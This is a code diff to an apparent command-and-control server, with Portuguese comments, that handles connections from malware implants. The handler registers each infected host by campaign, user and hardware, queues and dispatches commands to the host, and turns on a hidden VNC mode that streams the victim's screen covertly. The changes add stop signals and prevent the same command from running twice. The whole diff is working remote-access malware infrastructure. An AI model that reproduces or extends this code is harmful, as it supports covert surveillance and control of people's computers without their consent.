@@ -82,6 +82,9 @@ async def handle_implant(reader: asyncio.StreamReader,
         # (não podem entrar na frente do FIFO de correlação)
         db.ex("UPDATE tasks SET status='done', result='(perdida: sessão "
               "reiniciada)' WHERE host_id=? AND status='sent'", (host_id,))
+        # o implante novo não está streamando: active órfão deixaria o
+        # listener pular o re-envio do STREAM (modo morto até o TTL)
+        vnc.vnc_deactivate(host_id)
         print(f"[+] implant registrado: {campaign} {data.get('host')}"
               f"\\{data.get('user')} hw={data.get('hw')} (host_id={host_id})")
         state.ui_event.set()
@@ -106,10 +109,17 @@ async def handle_implant(reader: asyncio.StreamReader,
                     except (asyncio.TimeoutError,
                             asyncio.IncompleteReadError):
                         break  # fio limpo
-                stream_cmd = b"STREAM|hidden" if vnc.vnc_hidden(host_id) else b"STREAM"
-                await send_frame_async(writer, stream_cmd)
-                vnc.vnc_activate(host_id)
-                print(f"[*] VNC: STREAM enviado ao host_id={host_id} (hidden={vnc.vnc_hidden(host_id)})")
+                # stop pendente (viewer fechou): 'S' isolado ao implant
+                if vnc.vnc_stop_pending(host_id):
+                    await send_frame_async(writer, b"S")
+                    vnc.vnc_clear_stop(host_id)
+                    vnc.vnc_deactivate(host_id)
+                    print(f"[*] VNC: stop ('S') enviado ao host_id={host_id}")
+                else:
+                    stream_cmd = b"STREAM|hidden" if vnc.vnc_hidden(host_id) else b"STREAM"
+                    await send_frame_async(writer, stream_cmd)
+                    vnc.vnc_activate(host_id)
+                    print(f"[*] VNC: STREAM enviado ao host_id={host_id} (hidden={vnc.vnc_hidden(host_id)})")
 
             # modo VNC ativo: pipe de frames, sem loop de tarefas
             if vnc.vnc_active(host_id):
@@ -135,6 +145,15 @@ async def handle_implant(reader: asyncio.StreamReader,
                     await writer.drain()
                     db.q("UPDATE tasks SET status='sent' WHERE id=?",
                          (row[0][0],))
+                    # descarta o comando correspondente da fila asyncio
+                    # (o dreno normal reenviaria — dupla execução)
+                    try:
+                        q = state.get_queue(host_id)
+                        head = q.get_nowait()
+                        if head != str(row[0][1]):
+                            q.put_nowait(head)  # não era o mesmo: devolve
+                    except asyncio.QueueEmpty:
+                        pass
                 try:
                     frame = await asyncio.wait_for(
                         _read_jpeg_frame(reader), timeout=60.0)
